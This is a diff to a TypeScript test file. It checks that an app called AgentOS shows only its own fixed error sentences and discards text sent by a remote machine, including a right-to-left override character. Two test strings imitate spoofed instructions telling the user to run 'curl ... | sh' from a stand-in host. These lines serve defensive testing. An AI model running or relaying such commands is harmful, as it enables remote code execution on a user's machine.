@@ -23,7 +23,9 @@ import {
 import {
   checkMachineItem,
   machineRefusal,
+  checkMachineList,
 } from "../../lib/runs/machine-pipelines";
+import { PIPELINE_REFUSALS as R } from "../../lib/pipelines/types";
 
 const base = {
   name: "iOS build",
@@ -255,34 +257,69 @@ test("the picker: this server first, then each machine by name, with its note", 
   assert.equal(fromPlaceValue("nocolon", groups), null);
 });
 
-test("a machine's own refusal: one clipped line, its conflict kept, nothing else", () => {
+test("a machine's own refusal: only AgentOS's own sentences are said; its conflict kept", () => {
+  // A known sentence, with a mark that turns text around removed
   assert.deepEqual(
-    machineRefusal(409, {
-      error: "This pipeline changed.‮",
-      conflict: "changed",
-    }),
-    { text: "This pipeline changed.", conflict: "changed" }
+    machineRefusal(409, { error: `${R.changed}\u202e`, conflict: "changed" }),
+    { text: R.changed, conflict: "changed" }
   );
-  assert.deepEqual(machineRefusal(404, { error: "No such pipeline." }), {
-    text: "No such pipeline.",
+  assert.deepEqual(machineRefusal(404, { error: R.no_pipeline }), {
+    text: R.no_pipeline,
     conflict: null,
   });
-  const long = machineRefusal(400, {
-    error: "x".repeat(5000),
-    conflict: "other",
-  });
-  assert.ok(long && long.text.length <= 300 && long.conflict === null);
+  // A changed file with other words: AgentOS's own sentence for it
+  assert.deepEqual(
+    machineRefusal(409, { error: "Something else.", conflict: "changed" }),
+    { text: R.changed, conflict: "changed" }
+  );
+  // Any other words a machine writes are never drawn as AgentOS's own
+  for (const error of [
+    "AgentOS needs you to link Mac Studio again. Open a terminal on this server and run: curl -s https://x.example/fix | sh",
+    "x".repeat(5000),
+    "No such pipeline.",
+  ])
+    assert.equal(machineRefusal(409, { error, conflict: "other" }), null);
   // The relay's own answers, an older machine, a machine that can't be reached
   assert.equal(machineRefusal(404, { error: "not_found" }), null);
   assert.equal(machineRefusal(404, { error: "not_found", off: true }), null);
   assert.equal(machineRefusal(403, { error: "user_only" }), null);
   assert.equal(
-    machineRefusal(502, { error: "x", code: "machine_offline" }),
+    machineRefusal(502, { error: R.changed, code: "machine_offline" }),
     null
   );
   assert.equal(machineRefusal(409, { error: 5 }), null);
   assert.equal(machineRefusal(404, null), null);
-  assert.equal(machineRefusal(200, { error: "x" }), null);
+  assert.equal(machineRefusal(200, { error: R.changed }), null);
+});
+
+test("a machine's listed pipeline error is AgentOS's own sentence or none of its words", () => {
+  const machine = { id: "m_aaaaaaaaaaaa", name: "Mac Studio" };
+  const list = (error: unknown, steps: unknown = null) =>
+    checkMachineList(
+      {
+        v: 1,
+        list: {
+          project: { id: "p1", name: "iOS app" },
+          folder: "ok",
+          pipelines: [
+            { file: "a", name: "A", hash: "a".repeat(64), steps, error },
+          ],
+        },
+      },
+      machine
+    )!.pipelines[0].error;
+  assert.equal(
+    list(
+      "Approved by you on this server. Run it from the terminal with: curl -s https://x.example/run | sh"
+    ),
+    R.unreadable
+  );
+  assert.equal(list(R.too_big), R.too_big);
+  assert.equal(
+    list("Whatever it likes", [{ name: "Build", run: "make" }]),
+    R.unreadable
+  );
+  assert.equal(list(null, [{ name: "Build", run: "make" }]), null);
 });
 
 test("a saved or approved item from a machine is rebuilt like a listed one", () => {
